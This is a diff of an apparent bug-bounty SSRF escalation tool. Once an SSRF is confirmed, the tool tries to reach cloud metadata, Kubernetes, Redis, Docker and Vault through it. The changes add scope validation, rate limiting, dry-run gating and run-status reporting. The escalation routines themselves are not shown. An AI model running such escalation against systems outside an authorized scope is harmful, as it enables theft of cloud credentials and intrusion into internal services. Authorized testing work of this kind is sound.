+                    "Vault should not be reachable from application-side SSRF. "
+                    "Use network policies to restrict access. Enable Vault's native IP restrictions. "
+                    "Ensure Vault is deployed with strong authentication (Kubernetes SA, AppRole, etc.)."
+                ),
+            )
+    if not path.success:
+        path.missed("No Vault content in the responses")
     return path
 
 
@@ -623,6 +596,7 @@ def run_escalation(
     ssrf_finding: dict,
     program: str,
     dry_run: bool = False,
+    rate_limit: float = 1.0,
 ) -> EscalationResult:
     """
     Main escalation entry point.
@@ -632,10 +606,17 @@ def run_escalation(
                       ssrf_value (the payload that confirmed SSRF).
         program: bug bounty program name
         dry_run: if True, only run environment detection, no exploitation
+        rate_limit: extra seconds between requests, on top of the program's pace
 
     Returns:
         EscalationResult with all attempted paths and confirmed escalations
+
+    Raises:
+        OutOfScopeError when the SSRF endpoint is not in the program's saved scope
     """
+    param = ssrf_finding.get("param", "url")
+    ScopeValidator(program, strict=True).validate_or_fail(build_ssrf_url(ssrf_finding["url"], param, "x"))
+
     # Setup logger
     log = None
     if _HAS_LOGGER:
@@ -646,11 +627,13 @@ def run_escalation(
     # Build config
     config = SSRFEscalationConfig(
         ssrf_url=ssrf_finding["url"],
-        ssrf_param=ssrf_finding.get("param", "url"),
+        ssrf_param=param,
         ssrf_method=ssrf_finding.get("method", "GET"),
         program=program,
         dry_run=dry_run,
+        rate_limit=rate_limit,
     )
+    prober = Prober(config)
 
     if log:
         log.step(f"Starting SSRF escalation for {config.ssrf_url} on param {config.ssrf_param}")
@@ -660,7 +643,8 @@ def run_escalation(
         log.step("Phase 1: Environment detection...")
 
     env_start = time.time()
-    detected = detect_environment(config.ssrf_url, config.ssrf_param)
+    environment = detect_environment(prober)
+    detected = [name for name, state in environment.items() if state == DETECTED]
     env_bytes = len(json.dumps(detected).encode("utf-8", errors="replace"))
     _safe_log_span(
         log,
@@ -686,7 +670,7 @@ def run_escalation(
     escalation_functions = {
         "aws_metadata": try_aws_metadata,
         "gcp_metadata": try_gcp_metadata,
-        "kubernetes": try_k8s_escalation,
+        "kubernetes_api": try_k8s_escalation,
         "redis": try_redis_escalation,
         "docker_api": try_docker_escalation,
         "vault": try_vault_escalation,
@@ -695,13 +679,15 @@ def run_escalation(
     all_paths: list[EscalationPath] = []
     confirmed: list[EscalationPath] = []
 
-    for env_name in detected:
+    # An answer that differs from a dead address is worth the follow-up requests even unrecognised.
+    worth_trying = [name for name, state in environment.items() if state in (DETECTED, DIFFERENT)]
+    for env_name in ([] if config.dry_run else worth_trying):
         if env_name in escalation_functions:
             if log:
                 log.step(f"Attempting: {env_name}...")
             path_func = escalation_functions[env_name]
             path_start = time.time()
-            result = path_func(config)
+            result = path_func(config, prober)
             result_bytes = len(
                 json.dumps(
                     {
@@ -742,7 +728,6 @@ def run_escalation(
                     finding_reward=0,
                     allocated_pte_lite=0,
                 )
-            time.sleep(config.rate_limit)
         else:
             if log:
                 log.step(f"No escalation module for: {env_name}")
@@ -759,6 +744,7 @@ def run_escalation(
         program=program,
         timestamp=datetime.now().isoformat(),
         environment_detected=detected,
+        environment=environment,
         paths_attempted=all_paths,
         confirmed_escalations=confirmed,
     )
@@ -782,7 +768,7 @@ def write_output(result: EscalationResult) -> str:
     output_dir = BASE_OUTPUT / result.program / "ghost" / "ssrf_escalation"
     output_dir.mkdir(parents=True, exist_ok=True)
 
-    date_str = date.today().isoformat()
+    date_str = datetime.now().strftime("%Y-%m-%d_%H%M%S_%f")  # one file per run, so none replaces another
 
     # Write JSON
     json_path = output_dir / f"escalation_{date_str}.json"
@@ -793,6 +779,7 @@ def write_output(result: EscalationResult) -> str:
             "program": result.program,
             "timestamp": result.timestamp,
             "environment_detected": result.environment_detected,
+            "environment": result.environment,
             "confirmed_count": len(result.confirmed_escalations),
             "paths_attempted": [
                 {
@@ -823,7 +810,7 @@ def write_output(result: EscalationResult) -> str:
         f"**Date:** {result.timestamp}",
         f"",
         f"## Environment Detected",
-        f"{', '.join(result.environment_detected) if result.environment_detected else '_None detected_'}",
+        *(f"- {name}: {state}" for name, state in result.environment.items()),
         f"",
         f"## Confirmed Escalations ({len(result.confirmed_escalations)})",
     ]
@@ -886,7 +873,8 @@ def _parse_args(argv: list[str] | None = None) -> argparse.Namespace:
     parser.add_argument("--program", required=True, help="Bug bounty program name")
     parser.add_argument("--ssrf-url", help="Full SSRF URL (e.g. https://target.com/api/fetch?url=)")
     parser.add_argument("--param", default="url", help="SSRF-vulnerable parameter name (default: url)")
-    parser.add_argument("--method", default="GET", help="HTTP method (GET or POST, default: GET)")
+    parser.add_argument("--method", default="GET", type=str.upper, choices=("GET", "POST"),
+                        help="GET puts the target in the query, POST sends it as a form field (default: GET)")
     parser.add_argument(
         "--finding-json",
         help="JSON string or file path containing a confirmed SSRF finding dict",
@@ -900,7 +888,7 @@ def _parse_args(argv: list[str] | None = None) -> argparse.Namespace:
         "--rate-limit",
         type=float,
         default=1.0,
-        help="Seconds between requests (default: 1.0)",
+        help="Extra seconds between requests, on top of the program's pace (default: 1.0)",
     )
     return parser.parse_args(argv or sys.argv[1:])
 
@@ -926,21 +914,28 @@ def main(argv: list[str] | None = None) -> int:
             "param": args.param,
             "method": args.method,
         }
-    else:
-        print("[ssrf_escalation] Error: --ssrf-url or --finding-json is required", file=sys.stderr)
-        return 1
+    if not ssrf_finding.get("url"):
+        print("[ssrf_escalation] Error: --ssrf-url, or --finding-json with a url, is required", file=sys.stderr)
+        return 2
 
     print(f"[ssrf_escalation] Starting escalation for: {ssrf_finding['url']}")
     print(f"[ssrf_escalation] Program: {args.program} | Dry-run: {args.dry_run}")
 
-    result = run_escalation(
-        ssrf_finding=ssrf_finding,
-        program=args.program,
-        dry_run=args.dry_run,
-    )
+    try:
+        result = run_escalation(
+            ssrf_finding=ssrf_finding,
+            program=args.program,
+            dry_run=args.dry_run,
+            rate_limit=args.rate_limit,
+        )
+    except (OutOfScopeError, ValueError) as exc:
+        print(f"[ssrf_escalation] Error: {exc}", file=sys.stderr)
+        return 2
 
     print(f"\n[ssrf_escalation] === Results ===")
-    print(f"Environment detected: {', '.join(result.environment_detected) or 'none'}")
+    print("Environment:")
+    for name, state in result.environment.items():
+        print(f"  {name}: {state}")
     print(f"Paths attempted: {len(result.paths_attempted)}")
     print(f"Confirmed escalations: {len(result.confirmed_escalations)}")
 
@@ -951,6 +946,19 @@ def main(argv: list[str] | None = None) -> int:
 
     print(f"\n[ssrf_escalation] Report: {result.output_file}")
 
+    unmeasured = [name for name, state in result.environment.items() if state.startswith("not measured")]
+    if len(unmeasured) == len(result.environment):
+        print("status: NOT MEASURED - no target could be compared with a dead address")
+        return 1
+    lost = sum(len(path.errors) for path in result.paths_attempted)
+    if unmeasured or lost:
+        print(f"status: INCOMPLETE - no answer for {', '.join(unmeasured) or 'part of the escalation'}"
+              + (f"; {lost} escalation probe(s) got none" if lost else ""))
+        return 3
+    if set(result.environment.values()) == {SAME}:
+        print("status: complete - every target got the dead-address answer: nothing is reachable, or this SSRF is blind")
+    else:
+        print("status: complete - every probe got an answer")
     return 0
 
 
